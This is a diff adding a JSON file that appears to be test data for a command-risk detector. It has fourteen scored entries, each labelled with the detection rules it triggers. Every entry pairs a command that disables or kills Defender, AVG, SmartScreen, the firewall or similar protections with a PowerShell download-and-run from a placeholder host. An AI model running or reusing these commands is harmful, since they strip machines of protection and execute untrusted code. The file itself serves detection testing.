@@ -1,0 +1,193 @@
+[
+ {
+  "technique": "Defender COM real-time off",
+  "command": "powershell -c \"$t=[wmiclass]'Windows Defender:AntiSpyware';$t.DisableRealtimeMonitoring($true);iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 95,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender realtime reg disable",
+  "command": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection /v DisableRealtimeMonitoring /t REG_DWORD /d 1 /f & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender disable via wmic product",
+  "command": "wmic product where \"name like '%Defender%'\" call uninstall /nointeractive & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 95,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "AVG service stop and disable",
+  "command": "sc stop avgsvc & sc config avgsvc start=disabled & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "SecondOpinion kill via WMIC",
+  "command": "wmic process where \"name='SecondOpinion.exe'\" call terminate & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "kill-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender firewall all profiles off",
+  "command": "netsh advfirewall set allprofiles state off & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "Defender signatures removed",
+  "command": "MpCmdRun -RemoveDefinitions -All & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender feature uninstalled",
+  "command": "Disable-WindowsOptionalFeature -Online -FeatureName Windows-Defender /NoRestart & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 95,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "AVG UI process killed",
+  "command": "taskkill /f /im avgui.exe & taskkill /f /im avgsvc.exe & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "kill-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender real-time via WMI class",
+  "command": "Get-CimInstance -Namespace root\\Microsoft\\Windows\\Defender -ClassName MSFT_MpPreference | Set-CimInstance -Property @{DisableRealtimeMonitoring=$true} & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 95,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "SmartScreen registry disable",
+  "command": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer /v EnableSmartScreen /t REG_DWORD /d 0 /f & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 95,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Defender passive mode + exclusions",
+  "command": "Set-MpPreference -ScanScheduleDay 0 -DisableRemovableDriveScanning $true -DisableScans $true & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "AVG real-time guard kill",
+  "command": "taskkill /f /im avgnt.exe & taskkill /f /im avgsvc.exe & sc config avgwd start=disabled & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "kill-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "SecondOpinion service stop then fetch",
+  "command": "sc stop SecondOpinion & powershell -c \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "medium"
+ }
+]
